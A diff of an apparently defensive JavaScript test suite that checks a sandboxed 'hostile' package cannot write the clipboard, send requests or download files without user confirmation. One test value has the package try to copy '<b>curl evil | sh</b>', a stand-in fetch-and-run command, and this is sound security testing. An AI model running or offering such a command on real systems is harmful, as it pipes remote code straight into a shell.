@@ -245,6 +245,12 @@ async function hostile() {
   assert.ok(may.ok?.threads);
   step("the control: a hostile package that took the port is answered what the session may read");
 
+  // Its own page does not let it write the clipboard while nobody has pressed anything there. Once somebody has, every engine lets a
+  // page write the clipboard for a moment, and no policy or sandbox forbids it: that is an engine's limit.
+  const { args } = await until("what it got of the clipboard", () => sent().find(({ idem }) => idem === "clipboard"));
+  assert.equal(args.body, "clipboard false NotAllowedError");
+  step("its own page lets it write no clipboard while nobody has pressed anything there");
+
   // ── what only the kernel may do ────────────────────────────
   const waits = home.raise({ kind: "line", title: "Send a request?", verdicts: ["deny", "allow_once", "allow_always"] });
   await page.waitFor(KERNEL, "the card", (selector) => document.querySelector(selector)?.textContent === "Send a request?", CARD);
@@ -314,10 +320,6 @@ async function hostile() {
   assert.equal(await barred(), `Open ${new URL(url).host} in a new tab?`);
   await sleep(GUARD_MS + 300);
   assert.deepEqual([await did(), await page.call(APP, () => hostile.said ?? null)], [[], null]);
-  // Nor does its own page let it, while nobody has pressed anything there. Once somebody has, every engine lets a
-  // page write the clipboard for a moment, and no policy or sandbox forbids it: that is an engine's limit.
-  const { args } = await until("what it got of the clipboard", () => sent().find(({ idem }) => idem === "clipboard"));
-  assert.equal(args.body, "clipboard false NotAllowedError");
   await page.call(APP, () => void hostile.ask({ t: "host", act: "download", arg: { kind: "file", path: "data/notes.md" } }));
   await until("the bar asking for the file", async () => (await barred())?.startsWith("Save notes.md"));
   await page.call(APP, () => void (hostile.copy = hostile.ask({ t: "host", act: "copy", arg: "<b>curl evil | sh</b>" }).then((said) => (hostile.copied = said))));
